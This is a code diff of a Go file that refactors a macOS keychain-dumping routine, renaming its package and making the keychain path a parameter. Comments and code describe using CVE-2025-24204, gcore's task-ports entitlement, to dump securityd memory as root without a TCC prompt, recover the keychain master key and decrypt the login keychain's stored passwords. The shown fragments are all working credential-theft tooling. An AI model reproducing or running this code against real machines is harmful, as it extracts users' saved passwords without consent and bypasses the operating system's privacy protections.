@@ -1,6 +1,6 @@
 //go:build darwin && keychain_gcore
 
-package masterkey
+package keychain
 
 // CVE-2025-24204: gcore holds the com.apple.system-task-ports.read entitlement, so a root process can
 // dump securityd memory without a TCC prompt; we scan the dump for the 24-byte keychain master key.
@@ -22,11 +22,6 @@ import (
 	"golang.org/x/sys/unix"
 
 	"github.com/moond4rk/keychainbreaker"
-)
-
-var (
-	homeDir, _        = os.UserHomeDir()
-	loginKeychainPath = homeDir + "/Library/Keychains/login.keychain-db"
 )
 
 func findProcessByName(name string, forceRoot bool) (int, error) {
@@ -58,8 +53,8 @@ type addressRange struct {
 	end   uint64
 }
 
-// decryptKeychainRecords requires root.
-func decryptKeychainRecords() ([]keychainbreaker.GenericPassword, error) {
+// dumpRecords reads the login keychain's records from a securityd memory dump; it requires root.
+func dumpRecords(keychainPath string) ([]keychainbreaker.GenericPassword, error) {
 	if os.Geteuid() != 0 {
 		return nil, errors.New("requires root privileges")
 	}
@@ -92,7 +87,7 @@ func decryptKeychainRecords() ([]keychainbreaker.GenericPassword, error) {
 		return nil, fmt.Errorf("no master key candidates found in securityd memory")
 	}
 
-	keychainBuf, err := os.ReadFile(loginKeychainPath)
+	keychainBuf, err := os.ReadFile(keychainPath)
 	if err != nil {
 		return nil, fmt.Errorf("read keychain: %w", err)
 	}
